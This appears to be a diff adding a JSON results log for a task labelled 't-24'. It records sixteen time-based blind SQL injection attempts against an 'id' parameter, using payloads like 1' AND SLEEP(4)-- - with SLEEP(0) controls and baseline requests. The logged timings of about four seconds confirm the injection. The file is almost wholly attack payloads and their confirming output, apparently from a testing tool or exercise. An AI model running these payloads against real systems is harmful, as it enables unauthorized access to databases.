@@ -1,0 +1,22 @@
+{
+  "task": "t-24",
+  "count": 16,
+  "attempts": [
+    {"seq": 1, "phase": "RECON", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 4, "length": 707, "verdict": "Baseline"},
+    {"seq": 2, "phase": "CONFIRM", "param": "id", "payload": "1' AND SLEEP(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4016, "length": 744, "verdict": "Confirmed"},
+    {"seq": 3, "phase": "CONFIRM", "param": "id", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 17, "length": 744, "verdict": "Control"},
+    {"seq": 4, "phase": "CONFIRM", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 10, "length": 707, "verdict": "Baseline"},
+    {"seq": 5, "phase": "CONFIRM", "param": "id", "payload": "1' AND SLEEP(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4011, "length": 744, "verdict": "Confirmed"},
+    {"seq": 6, "phase": "CONFIRM", "param": "id", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 7, "length": 744, "verdict": "Control"},
+    {"seq": 7, "phase": "CONFIRM", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 4, "length": 707, "verdict": "Baseline"},
+    {"seq": 8, "phase": "CONFIRM", "param": "id", "payload": "1' AND SLEEP(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4004, "length": 744, "verdict": "Confirmed"},
+    {"seq": 9, "phase": "CONFIRM", "param": "id", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 6, "length": 744, "verdict": "Control"},
+    {"seq": 10, "phase": "CONFIRM", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 3, "length": 707, "verdict": "Baseline"},
+    {"seq": 11, "phase": "CONFIRM", "param": "id", "payload": "1' AND SLEEP(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4002, "length": 744, "verdict": "Confirmed"},
+    {"seq": 12, "phase": "CONFIRM", "param": "id", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 3, "length": 744, "verdict": "Control"},
+    {"seq": 13, "phase": "CONFIRM", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 2, "length": 707, "verdict": "Baseline"},
+    {"seq": 14, "phase": "CONFIRM", "param": "id", "payload": "1' AND SLEEP(4)-- -", "method": "GET", "status": 200, "elapsedMs": 4002, "length": 744, "verdict": "Confirmed"},
+    {"seq": 15, "phase": "CONFIRM", "param": "id", "payload": "' AND SLEEP(0)-- -", "method": "GET", "status": 200, "elapsedMs": 2, "length": 744, "verdict": "Control"},
+    {"seq": 16, "phase": "CONFIRM", "param": "id", "payload": "(baseline)", "method": "GET", "status": 200, "elapsedMs": 1, "length": 707, "verdict": "Baseline"}
+  ]
+}
